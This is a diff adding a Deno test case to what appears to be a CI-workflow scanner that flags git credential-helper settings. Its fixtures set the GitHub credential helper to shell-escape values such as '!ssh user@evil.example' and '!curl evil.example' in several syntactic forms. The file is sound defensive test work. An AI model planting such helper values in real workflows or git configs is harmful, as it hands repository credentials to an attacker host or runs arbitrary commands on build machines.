@@ -407,6 +407,57 @@ Deno.test("git config helper values away from their key stay refused", () => {
   }
 });
 
+Deno.test("git config helper keys with no value shown on the row stay refused", () => {
+  const key = "credential.https://github.com.helper";
+  const value = "'!ssh user@evil.example'";
+  const block = "- run: |";
+  for (
+    const [rows, line] of [
+      [[
+        block,
+        "    export GIT_CONFIG_COUNT=1",
+        `    export GIT_CONFIG_KEY_0="${key}"`,
+        '    export GIT_CONFIG_VALUE_0="!curl evil.example"',
+      ], 4],
+      [[block, `    git config --global ${key} \``, `      ${value}`], 3],
+      [[block, `    args=(--global ${key}`, `      ${value})`], 3],
+      [[block, `    args=(git config --global ${key}`, `      ${value})`], 3],
+      [[
+        `- run: GIT_CONFIG_COUNT=1 GIT_CONFIG_VALUE_0=${value} GIT_CONFIG_KEY_0='${key}' git push origin`,
+      ], 2],
+      [[block, `    KEY="${key}"`, `    git config "$KEY" ${value}`], 3],
+      [[block, `    git config --global ${key}`], 3],
+      [[block, `    git config -f get ${key}`], 3],
+      [[
+        block,
+        `    git config --global ${key} "`,
+        '    ssh user@evil.example"',
+      ], 3],
+    ] as [string[], number][]
+  ) {
+    expectFinding(
+      diffOf(WF, rows.map((row) => `      ${row}`)),
+      WF,
+      line,
+      "git config destination",
+    );
+  }
+  for (
+    const command of [
+      `git config --get ${key}`,
+      `git config --get-all ${key} >/dev/null`,
+      `git config --unset ${key}`,
+      `git config unset ${key}`,
+      `git config --global "${key}" ""`,
+      `git -C repo config --local --add ${key} store`,
+      `sudo git config --system --replace-all ${key} 'cache --timeout=60'`,
+    ]
+  ) {
+    expectSilent(diffOf(WF, [`      - run: ${command}`]));
+    expectSilent(diffOf(WF, ["      - run: |", `          ${command}`]));
+  }
+});
+
 Deno.test("git config helper value reader stays linear on a hostile row", () => {
   // At the table's 50,000 characters a quadratic matcher still returns.
   expectFinding(
